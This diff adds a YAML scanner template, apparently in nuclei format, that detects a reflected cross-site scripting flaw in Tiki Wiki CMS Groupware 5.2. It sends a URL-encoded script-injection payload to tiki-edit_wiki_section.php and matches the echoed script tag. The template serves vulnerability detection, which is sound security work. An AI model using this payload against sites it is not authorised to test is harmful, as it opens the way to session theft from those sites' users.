@@ -1,0 +1,39 @@
+id: tikiwiki-reflected-xss
+name: Tiki Wiki CMS Groupware 5.2 - Cross-Site Scripting
+author: madrobot
+severity: high
+description: Tiki Wiki CMS Groupware 5.2 contains a cross-site scripting vulnerability. An attacker can execute arbitrary script in the browser of an unsuspecting user in the context of the affected site. This can allow the attacker to steal cookie-based authentication credentials and launch other attacks.
+tags:
+- packetstorm
+- edb
+- xss
+- tikiwiki
+- vuln
+- nuclei
+references:
+- https://packetstormsecurity.com/files/94255/Tiki-Wiki-CMS-Groupware-5.2-Cross-Site-Scripting.html
+- https://www.exploit-db.com/exploits/15174
+info:
+  cwe-id: CWE-79
+  cvss-score: 7.2
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:N
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /tiki-5.2/tiki-edit_wiki_section.php?type=%22%3E%3Cscript%3Ealert(31337)%3C/script%3E
+  - /tiki-edit_wiki_section.php?type=%22%3E%3Cscript%3Ealert(31337)%3C/script%3E
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: word
+    words:
+    - <script>alert(31337)</script>
+  - type: word
+    part: header
+    words:
+    - text/html
+    case-insensitive: true
